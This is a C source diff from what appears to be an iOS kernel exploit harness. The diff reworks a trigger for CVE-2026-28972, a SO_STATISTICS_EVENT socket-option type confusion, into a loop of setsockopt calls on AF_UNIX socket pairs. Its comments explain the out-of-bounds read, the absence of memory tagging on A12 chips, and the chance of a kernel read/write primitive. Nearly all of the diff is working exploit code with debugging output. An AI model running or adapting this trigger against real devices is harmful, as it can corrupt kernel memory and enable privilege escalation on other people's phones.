@@ -490,7 +490,6 @@ static void ipv6_send_raw(const uint8_t *pkt, size_t len)
 }
 
 static void cmsg_leak_test(void);
-static void soe_typeconfusion(void);
 
 static void ipv6_recon(void)
 {
@@ -788,31 +787,22 @@ static void ipv6_recon(void)
         while ((dr = recv(rx, db, sizeof(db), MSG_DONTWAIT)) > 0) drained++;
         printf("[i] ipv6: drained %d stale datagrams\n", drained);
     }
-    // blocking listen window: PC blast hits port 45678 here
-    for (int i = 0; i < 12; i++) {
-        struct timeval tv = {5, 0};
-        setsockopt(rx, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
-        mh.msg_controllen = sizeof(cbuf);
-        ssize_t rr = recvmsg(rx, &mh, 0);
-        if (rr > 0) {
-            printf("[i] ipv6: LAN RX %zd bytes controllen=%u flags=0x%x\n",
-                   rr, (unsigned)mh.msg_controllen, mh.msg_flags);
-            // dump cmsg headers
-            for (struct cmsghdr *c = CMSG_FIRSTHDR(&mh); c;
-                 c = CMSG_NXTHDR(&mh, c)) {
-                printf("[i]   cmsg lvl=%d type=%d len=%zu data0=%02x%02x%02x%02x\n",
-                       c->cmsg_level, c->cmsg_type, (size_t)c->cmsg_len,
-                       c->cmsg_len > 16 ? ((uint8_t*)c)[16] : 0,
-                       c->cmsg_len > 17 ? ((uint8_t*)c)[17] : 0,
-                       c->cmsg_len > 18 ? ((uint8_t*)c)[18] : 0,
-                       c->cmsg_len > 19 ? ((uint8_t*)c)[19] : 0);
-            }
-        } else if (rr < 0 && errno != EAGAIN && errno != EWOULDBLOCK) {
-            printf("[i] ipv6: recv err %d\n", errno);
+    // CVE-2026-28972 type confusion: no MTE on A12, loop several events
+#ifndef SO_STATISTICS_EVENT
+#define SO_STATISTICS_EVENT 0x1123
+#endif
+    for (int64_t ev = 1; ev <= 8; ev++) {
+        int sv[2];
+        if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) < 0) {
+            printf("[i] 28972: socketpair errno=%d\n", errno); break;
         }
+        printf("[i] 28972: firing SO_STATISTICS_EVENT ev=%lld...\n", ev);
+        int r = setsockopt(sv[0], SOL_SOCKET, SO_STATISTICS_EVENT, &ev, sizeof(ev));
+        int e = errno;
+        printf("[i] 28972: ev=%lld survived r=%d errno=%d\n", ev, r, e);
+        close(sv[0]); close(sv[1]);
+        usleep(100000);
     }
-    // CVE-2026-28972 type confusion LAST: may panic/corrupt kernel
-    soe_typeconfusion();
     printf("[i] ipv6: all sweeps done\n");
     close(tx);
     close(rx);
@@ -872,27 +862,6 @@ static void cmsg_leak_test(void)
     }
     printf("[i] 43654: leak done nonzero=%d/%d\n", nz, tot);
     close(udp);
-}
-
-// ===== CVE-2026-28972 (real): SO_STATISTICS_EVENT type confusion =====
-// sosetopt() casts so_pcb to inpcb without domain check; on AF_UNIX the pcb
-// is a 200-byte unpcb but inpcb fields are read at offset 0x230 -> OOB.
-// On A19Pro MTE kills it; A12 has no MTE -> potential kernel r/w primitive.
-#ifndef SO_STATISTICS_EVENT
-#define SO_STATISTICS_EVENT 0x1123
-#endif
-static void soe_typeconfusion(void)
-{
-    int sv[2];
-    if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) < 0) {
-        printf("[i] 28972: socketpair errno=%d\n", errno); return;
-    }
-    int64_t ev = 1; // SO_STATISTICS_EVENT_ENTER_CELLFALLBACK
-    printf("[i] 28972: firing SO_STATISTICS_EVENT on AF_UNIX socket...\n");
-    int r = setsockopt(sv[0], SOL_SOCKET, SO_STATISTICS_EVENT, &ev, sizeof(ev));
-    int e = errno;
-    printf("[i] 28972: setsockopt survived r=%d errno=%d\n", r, e);
-    close(sv[0]); close(sv[1]);
 }
 
 // ===== App shell =====
